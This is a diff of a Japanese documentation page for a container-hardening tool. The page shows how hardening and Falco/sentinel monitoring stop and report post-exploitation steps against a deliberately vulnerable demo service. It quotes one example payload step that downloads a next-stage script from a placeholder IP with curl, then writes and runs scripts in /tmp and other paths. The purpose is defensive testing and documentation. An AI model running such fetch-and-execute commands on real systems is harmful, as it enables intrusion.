@@ -2,19 +2,20 @@
 
 [English](detection-demo.md)
 
-このページでは、**わざと脆弱にした**サービスを HardBase が守る様子を示します。サービス内部で
-バッファオーバーフロー / RCE が起きた *後* に攻撃者のペイロードが行うことを再現し、硬化が何を
-止め、監視側が何を報告するかを取得します。以下のログはすべて、本リポジトリで実際に取得した
-出力です。
+このページでは、**わざと脆弱にした**サービスを HardBase が守る様子を示し、硬化が何を止め、監視側が
+何を報告するかを取得します。以下のログはすべて、本リポジトリで実際に取得した出力です。
 
-> 脆弱なサービスは、このテストのためだけに作った使い捨てのデモです。出荷するイメージには
-> **含まれません** — HardBase の製品リポジトリに、意図的なコマンド実行エンドポイントを持つ
-> サービスを置くべきではありません。
+> **実際に行ったこと。** 本物のバッファオーバーフローのエクスプロイトは**書いても実行してもいません**。
+> 使い捨てのサービスに HTTP エンドポイントを用意し、それを叩くと、メモリ破壊による RCE の *後* に
+> 攻撃者のペイロードが行う動作（`curl` で次段取得、`echo` でスクリプトを書いて実行）を直接実行します。
+> このテストの目的は、侵入後の動作に対する防御と検知の確認であって、エクスプロイト成立そのものでは
+> ありません。脆弱なサービスは出荷イメージには**含まれません** — HardBase の製品リポジトリに、
+> 意図的なコマンド実行エンドポイントを置くべきではありません。
 
 ## シナリオ
 
-攻撃者が Web サービスのメモリ破壊バグを見つけ、RCE に成功したとします。ペイロードは、よくある
-侵入後の手口を試します。
+メモリ破壊バグ経由で攻撃者が既に RCE に成功している前提とします（この段階は再現しません）。
+ペイロードはよくある侵入後の手口を試し、それをエンドポイントが直接実行します。
 
 1. **次の段階をダウンロードする** — `curl http://203.0.113.7/x.sh`（だめなら `/bin/sh` に切り替え）。
 2. **コードをディスクに書いて実行する** — `/app`、`/etc`、そして `/tmp` に `echo` でスクリプトを
@@ -51,52 +52,88 @@ capabilities 全削除、`no-new-privileges`、`/tmp` は `noexec,nosuid,nodev` 
 
 ## 監視側の報告
 
-### sentinel（常時稼働・カーネルサポート不要）
+監視は2つのレイヤーに分かれ、どちらがどの段階を見るかが重要です。
 
-`sentinel` は読み取り専用のソケットプロキシ経由で Docker のイベントストリームを監視します。
-HardBase コンテナへの `exec` は `high` で報告されます — コンテナにシェルがなく着地できなくても、
-試み自体が記録されます。デモを調査中に取得した実イベント：
+- **sentinel** は **Docker のイベントストリーム**（読み取り専用ソケットプロキシ経由）を読みます。
+  Docker API 上の操作（`docker exec`、`docker run`）は見えますが、**実行中プロセスの内部**は見えません。
+- **Falco** は **カーネルのシステムコール**を読みます。コンテナ内部のペイロード動作（サービスプロセスが
+  発行する `execve`/`open`）を見られる唯一のレイヤーです。
 
-```json
-{"time":"...","type":"detection.container_exec","severity":"high","source":"docker",
- "rule":"exec-into-container","message":"Unexpected exec into a HardBase container: vuln-demo",
- "container":{"name":"vuln-demo","image":"hardbase/vuln-demo:dev"},"process":{"cmdline":"/bin/sh "}}
-{"time":"...","type":"detection.container_exec","severity":"high","source":"docker",
- "rule":"exec-into-container","container":{"name":"vuln-demo"},"process":{"cmdline":"/tmp/x.sh "}}
-```
+### 段階ごとの対応
 
-フルスタックのサンプルに対して実際に取得した様子です。運用者がシェル、続いて `curl` を試し、
-さらに硬化を外したイメージを起動すると、各試行が `sentinel` のストリームに現れます。
+凡例：**実機で確認済み** = 今回のテストで実際にイベントを取得できた。**ルール検証済み** = 捉える
+ルールは存在し読み込めるが、この環境では Falco の eBPF プローブが起動できず、実アラートは取得して
+いない（下記の注記参照）。
 
-![exec の試行と硬化違反をリアルタイムに報告する sentinel](assets/demo.gif)
+| ペイロードの手順 | 阻止したもの | 報告するルール | レイヤー | この環境での状態 |
+| --- | --- | --- | --- | --- |
+| `exec curl …`（失敗） | curl不在 | `HardBase Failed Exec`（error） | Falco | ルール検証済み |
+| `exec /bin/sh …`（失敗） | シェル不在 | `HardBase Failed Exec`（error） | Falco | ルール検証済み |
+| write `/app/x.sh`（失敗） | 読み取り専用 | `HardBase Denied Write`（warning） | Falco | ルール検証済み |
+| write `/etc/x.sh`（失敗） | 読み取り専用 | `HardBase Denied Write`（warning） | Falco | ルール検証済み |
+| write `/tmp/x.sh`（成功） | —（/tmpは許可） | *通知なし — 設計どおり*（/tmpは`writable`） | — | 該当なし |
+| `exec /tmp/x.sh`（失敗） | /tmpが`noexec` | `HardBase Failed Exec`（error） | Falco | ルール検証済み |
 
-HardBase イメージを硬化なしで起動した場合も報告されます：
+対応についての注記：
 
-```json
-{"type":"detection.hardening_violation","severity":"high","source":"docker",
- "container":{"name":"demo-violation"},
- "details":{"violations":"rootfs_writable,runs_as_root,no_new_privileges_missing"}}
-```
+- **失敗した `execve`**（curl不在・シェル不在・/tmpのnoexec）は `HardBase Failed Exec` が捉えます
+  （失敗 `execve`＝`evt.rawres < 0` を条件）。critical の `HardBase Fileless Or Tmp Execution` は
+  `/tmp` からの**成功した**実行だけで発報します。今回は失敗したので、適用されるのは `Failed Exec` です。
+- **読み取り専用に拒否された書き込み**は、新しい `HardBase Denied Write` ルール（書き込み目的の `open` が
+  `EROFS` で失敗）が捉えます。これが無いと通知は出ません。既定の `Unexpected File Write` は、許可外パスへの
+  **成功した**書き込みだけを対象にするためです（`open_write` マクロは有効な fd を要求）。つまりこの段階は
+  従来「防御はするが無通知」でしたが、新ルールで拒否された試み自体を可視化します。
 
-### Falco（任意・コンテナ *内部* の試みを捉える）
-
-上記の手順はサービスプロセスの **内部** で起きるため、Docker のイベントストリームからは見えません。
-そこは Falco の担当です。この攻撃に対応するルールは `policy.yaml` から生成され、
-[`policies/falco/hardbase_rules.yaml`](../policies/falco/hardbase_rules.yaml) に収録されています。
-
-| 攻撃者の手順 | Falco ルール | 重要度 |
-| --- | --- | --- |
-| `curl` / `/bin/sh` の `execve` 失敗 | `HardBase Failed Exec` | error |
-| `/tmp` からのファイル実行 | `HardBase Fileless Or Tmp Execution` | critical |
-| `writable` 以外への書き込み | `HardBase <svc> Unexpected File Write` | error |
-| `egress` 以外への通信 | `HardBase <svc> Unexpected Egress` | critical |
-
-これらのルールは Falco の既定ルールセットと一緒に問題なく読み込まれます：
+これらのルールは [`policies/falco/hardbase_rules.yaml`](../policies/falco/hardbase_rules.yaml) に収録・生成され、
+Falco の既定ルールセットと一緒に問題なく読み込まれます。
 
 ```text
 /etc/falco/rules.d/hardbase_rules.yaml | schema validation: ok
 /etc/falco/rules.d/hardbase_rules.yaml: Ok, with warnings
 ```
+
+### 実機で取得できた sentinel イベント
+
+上記のペイロード手順はコンテナ内部なので sentinel には見えません。sentinel が実機で報告したのは、
+**別に行ったホスト側の操作** — Docker アクセスを持つ運用者による `docker exec`／`docker run` — です。
+コマンドがシェルや curl の不在で失敗しても、sentinel は Docker API の呼び出し自体を見るため発報します。
+
+```json
+{"type":"detection.container_exec","severity":"high","source":"docker","rule":"exec-into-container",
+ "message":"Unexpected exec into a HardBase container: vuln-demo","process":{"cmdline":"/bin/sh "}}
+{"type":"detection.container_exec","severity":"high","source":"docker","rule":"exec-into-container",
+ "container":{"name":"vuln-demo"},"process":{"cmdline":"/tmp/x.sh "}}
+{"type":"detection.hardening_violation","severity":"high","source":"docker",
+ "container":{"name":"demo-violation"},
+ "details":{"violations":"rootfs_writable,runs_as_root,no_new_privileges_missing"}}
+```
+
+フルスタックのサンプルに対して実機で取得した様子です。運用者がシェル、続いて `curl` を（いずれも
+`docker exec` で）試し、さらに硬化を外したイメージを起動すると、各操作が `sentinel` のストリームに
+現れます。
+
+![docker exec の試行と硬化違反をリアルタイムに報告する sentinel](assets/demo.gif)
+
+つまり、`high` の sentinel アラートは**ホスト側の `docker exec`／`docker run`** に対応するもので、
+コンテナ内部のペイロードに対するものではありません。内部の各段階の検知は Falco の担当です（上の表）。
+
+## 検知の送り先：SIEM
+
+すべての検知 — sentinel 自身のものも Falco のものも — は sentinel を通って同じ送り先に届きます。
+
+```text
+Falco（コンテナ内部）  --HTTP POST-->  sentinel:2801/falco
+sentinel（Dockerイベント）------------>  sentinel
+                                          |  OCSF風の共通形式に正規化
+                                          +--> stdout（JSON Lines）
+                                          +--> syslog （RFC 5424: udp / tcp / tls）
+                                          +--> webhook（raw JSON または Splunk HEC）
+```
+
+Falco はアラートを sentinel に POST し、sentinel はそれを `detection.runtime` として再送し、設定済みの
+全出力先へ同時にファンアウトします（`MIN_SEVERITY` で足切り）。送り先は `.env` で設定します
+（`SYSLOG_ADDR`、`WEBHOOK_URL`／`WEBHOOK_AUTH`／`WEBHOOK_FORMAT`、`MIN_SEVERITY`）。この経路は
+`make test-logging` で検証済みで、`detection.*` が syslog（TCP）と Webhook の両方へ届くことを確認しています。
 
 ## テスト環境についての正直な注記
 
@@ -114,11 +151,12 @@ Error: unable to configure the libpman state.
 したがって、この環境では：
 
 - **実機で確認済み：** 上記の硬化の結果と、`sentinel` の `detection.container_exec` および
-  `detection.hardening_violation` イベント（これらは Docker のイベントストリーム由来で、eBPF は不要）。
-- **ロード検証のみ：** コンテナ内部の `curl`/`sh`/`/tmp` の試みを捉える Falco ルール。構文と読み込みは
-  検証済みですが、この攻撃に対する Falco の実アラートを取得するには、eBPF/BTF 対応（カーネル 5.8+）で
-  特権コンテナを起動できる通常の Linux ホストが必要です。そこでは
-  `docker compose --profile falco up -d` で有効になります。
+  `detection.hardening_violation` イベント（Docker のイベントストリーム由来で eBPF は不要）。
+- **ルール検証済みのみ：** 段階別の表にある Falco ルールすべて — `HardBase Failed Exec` と新規の
+  `HardBase Denied Write`。構文と読み込みは検証済みですが、内部段階の実アラート取得には、eBPF/BTF 対応
+  （カーネル 5.8+）で特権コンテナを起動できる通常の Linux ホストが必要で、そこで
+  `docker compose --profile falco up -d` により有効になります。これらが実トラフィックで発報する様子は
+  未確認で、表にもそのとおり記しています。
 
 ## 再現方法
 
@@ -131,5 +169,5 @@ cd examples/full-stack
 docker compose --profile falco up -d
 # 脆弱なエンドポイントを叩いてから：
 docker compose logs sentinel | grep detection   # exec・硬化違反
-docker compose logs falco                        # コンテナ内部の exec 失敗 / tmp 実行アラート
+docker compose logs falco                        # コンテナ内部の exec 失敗 / 書き込み拒否アラート
 ```
